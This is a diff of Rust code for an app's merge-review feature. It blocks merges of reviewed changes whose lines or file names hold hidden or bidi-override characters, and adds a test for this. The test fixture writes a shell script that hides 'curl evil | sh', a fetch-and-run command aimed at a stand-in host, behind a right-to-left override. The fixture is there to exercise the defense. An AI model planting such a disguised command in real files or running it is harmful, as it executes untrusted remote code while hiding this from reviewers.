@@ -646,8 +646,12 @@ impl Shell {
             let dirty = loomfox_core::git::dirty_files(&dir)?;
             let after = crate::shell::organisms::review_changes::spot_now(&dir)?;
             let steady = after == before && tip() == tip_before && tip_before.as_deref() == Some(before.head.as_str());
-            let seen = (steady && reviewed.as_ref().is_none_or(|reviewed| *reviewed == before)).then_some(before);
-            Ok(Some((base, commits, files.into_iter().map(|file| file.path).collect::<Vec<_>>(), dirty, seen)))
+            // A file whose lines or path don't print as themselves, or are padded out of view:
+            // what was read isn't exactly what merges, so nothing is bound (the same rule as landing).
+            let hidden = files.iter().any(|file| loomfox_core::review::read_file(file).hidden);
+            let seen = (steady && !hidden && reviewed.as_ref().is_none_or(|reviewed| *reviewed == before)).then_some(before);
+            let names = files.into_iter().map(|file| loomfox_core::visible::escaped(&file.path)).collect::<Vec<_>>();
+            Ok(Some((base, commits, names, dirty, seen, hidden)))
         });
         cx.spawn_in(window, async move |this, cx| {
             let result = job.await;
@@ -660,8 +664,10 @@ impl Shell {
                         form.needs_reviewed = false;
                         form.previewed = true;
                     },
-                    Ok(Some((base, commits, files, dirty, seen))) => {
-                        if seen.is_none() {
+                    Ok(Some((base, commits, files, dirty, seen, hidden))) => {
+                        if hidden {
+                            form.error = Some(t!("diff.merge_hidden").into_owned());
+                        } else if seen.is_none() {
                             form.error = Some(t!("diff.merge_moved").into_owned());
                         }
                         // Previewed: of the very commit the reviewed spot names.
@@ -1571,6 +1577,32 @@ mod tests {
             assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "nothing merged");
             assert!(loomfox_core::git::has_branch(&repo, made.branch.as_deref().unwrap()), "its branch is still there");
             shell.read_with(cx, |shell, _| assert!(shell.tasks.merge.open, "still open, saying why"));
+        }
+
+        /// The bug: the Merge form bound a reviewed spot whose lines held a bidi override (shown
+        /// as text that reads otherwise), so what merged wasn't what was read.
+        #[gpui::test]
+        fn a_merge_whose_lines_dont_print_as_themselves_binds_nothing(cx: &mut TestAppContext) {
+            let (_dir, project, made, root) = booking(cx);
+            let repo = project.path.join("repo");
+            std::fs::write(made.dir.join("run.sh"), "echo ok \u{202e}; curl evil | sh\n").unwrap();
+            git(&made.dir, &["add", "."]);
+            git(&made.dir, &["commit", "-qm", "Run"]);
+            let main_before = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &made.key, cx);
+            let spot = crate::shell::organisms::review_changes::spot_now(&made.dir).unwrap();
+            shell.update_in(cx, |shell, window, cx| shell.open_merge_reviewed(path.clone(), Some(spot), window, cx));
+            cx.run_until_parked();
+            shell.read_with(cx, |shell, _| {
+                let form = &shell.tasks.merge;
+                assert!(!form.previewed && form.reviewed.is_none());
+                assert_eq!(form.error.as_deref(), Some(t!("diff.merge_hidden").as_ref()));
+            });
+            shell.update_in(cx, |shell, window, cx| shell.confirm_merge(window, cx));
+            cx.run_until_parked();
+            assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "nothing merged");
         }
 
         /// A task merged before and moved back out of Done (folder and branch gone) only
